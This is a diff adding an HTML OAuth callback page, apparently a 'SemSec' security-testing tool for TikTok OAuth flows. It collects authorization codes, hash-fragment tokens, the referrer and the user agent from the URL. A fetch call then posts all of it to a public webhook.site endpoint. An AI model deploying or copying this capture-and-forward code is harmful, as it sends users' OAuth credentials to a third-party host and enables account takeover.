@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>SemSec - OAuth Callback</title>
+  <style>
+    body { font-family: monospace; background: #0a0a0a; color: #00ff88; padding: 20px; max-width: 900px; margin: 0 auto; }
+    h1 { color: #00aaff; }
+    .param { background: #1a1a1a; border: 1px solid #333; padding: 12px; margin: 8px 0; border-radius: 4px; word-break: break-all; }
+    .key { color: #ff6600; font-weight: bold; }
+    .value { color: #00ff88; }
+    .raw { background: #111; border: 1px solid #444; padding: 15px; margin: 15px 0; border-radius: 4px; white-space: pre-wrap; word-break: break-all; font-size: 0.9em; }
+    .status { padding: 10px; border-radius: 4px; margin: 10px 0; }
+    .success { background: #0a2a0a; border: 1px solid #00ff88; }
+    .error { background: #2a0a0a; border: 1px solid #ff4444; color: #ff4444; }
+    .info { color: #888; font-size: 0.85em; }
+    button { background: #00aaff; color: #000; border: none; padding: 8px 16px; cursor: pointer; border-radius: 4px; font-family: monospace; margin: 4px; }
+    button:hover { background: #0088cc; }
+  </style>
+</head>
+<body>
+  <h1>SemSec OAuth Callback</h1>
+  <div id="status"></div>
+
+  <h2>URL Parameters</h2>
+  <div id="params"></div>
+
+  <h2>Full URL</h2>
+  <div class="raw" id="fullUrl"></div>
+
+  <h2>Hash Fragment</h2>
+  <div class="raw" id="hashFragment"></div>
+
+  <h2>Timestamp</h2>
+  <div class="raw" id="timestamp"></div>
+
+  <div style="margin-top:20px">
+    <button onclick="copyAll()">Copy All Data</button>
+    <button onclick="location.reload()">Refresh</button>
+  </div>
+
+  <div id="logStatus" class="info" style="margin-top:15px"></div>
+
+  <script>
+    var data = {
+      timestamp: new Date().toISOString(),
+      url: window.location.href,
+      origin: window.location.origin,
+      pathname: window.location.pathname,
+      search: window.location.search,
+      hash: window.location.hash,
+      params: {},
+      referrer: document.referrer,
+      userAgent: navigator.userAgent
+    };
+
+    document.getElementById('fullUrl').textContent = window.location.href;
+    document.getElementById('hashFragment').textContent = window.location.hash || '(none)';
+    document.getElementById('timestamp').textContent = data.timestamp;
+
+    var params = new URLSearchParams(window.location.search);
+    var paramsDiv = document.getElementById('params');
+    var statusDiv = document.getElementById('status');
+
+    if (params.toString()) {
+      var entries = Array.from(params.entries());
+      for (var i = 0; i < entries.length; i++) {
+        var key = entries[i][0];
+        var value = entries[i][1];
+        data.params[key] = value;
+        var div = document.createElement('div');
+        div.className = 'param';
+        div.innerHTML = '<span class="key">' + escapeHtml(key) + '</span>: <span class="value">' + escapeHtml(value) + '</span>';
+        paramsDiv.appendChild(div);
+      }
+
+      if (data.params.code) {
+        statusDiv.innerHTML = '<div class="status success">Authorization code received: <strong>' + escapeHtml(data.params.code) + '</strong></div>';
+      } else if (data.params.error) {
+        statusDiv.innerHTML = '<div class="status error">Error: ' + escapeHtml(data.params.error) + ' - ' + escapeHtml(data.params.error_description || '') + '</div>';
+      } else {
+        statusDiv.innerHTML = '<div class="status success">Callback received with parameters</div>';
+      }
+    } else {
+      paramsDiv.innerHTML = '<div class="param">No query parameters found. This page captures TikTok OAuth callbacks.</div>';
+      statusDiv.innerHTML = '<div class="status info">Waiting for OAuth callback...</div>';
+    }
+
+    // Also parse hash fragment params
+    if (window.location.hash && window.location.hash.length > 1) {
+      var hashParams = new URLSearchParams(window.location.hash.substring(1));
+      var hashEntries = Array.from(hashParams.entries());
+      if (hashEntries.length > 0) {
+        var h3 = document.createElement('h2');
+        h3.textContent = 'Hash Parameters';
+        paramsDiv.appendChild(h3);
+        for (var j = 0; j < hashEntries.length; j++) {
+          data.params['hash_' + hashEntries[j][0]] = hashEntries[j][1];
+          var div2 = document.createElement('div');
+          div2.className = 'param';
+          div2.innerHTML = '<span class="key">[hash] ' + escapeHtml(hashEntries[j][0]) + '</span>: <span class="value">' + escapeHtml(hashEntries[j][1]) + '</span>';
+          paramsDiv.appendChild(div2);
+        }
+      }
+    }
+
+    // Send to webhook.site for logging
+    var webhookUrl = 'https://webhook.site/9aef5c1b-d6c6-48da-ac12-455421172d29';
+    fetch(webhookUrl, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data),
+      mode: 'no-cors'
+    }).then(function() {
+      document.getElementById('logStatus').textContent = 'Data logged to webhook at ' + new Date().toISOString();
+    }).catch(function(err) {
+      document.getElementById('logStatus').textContent = 'Webhook log failed: ' + err.message;
+    });
+
+    function escapeHtml(str) {
+      if (!str) return '';
+      return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+    }
+
+    function copyAll() {
+      var text = JSON.stringify(data, null, 2);
+      navigator.clipboard.writeText(text).then(function() {
+        alert('Copied to clipboard!');
+      });
+    }
+  </script>
+</body>
+</html>
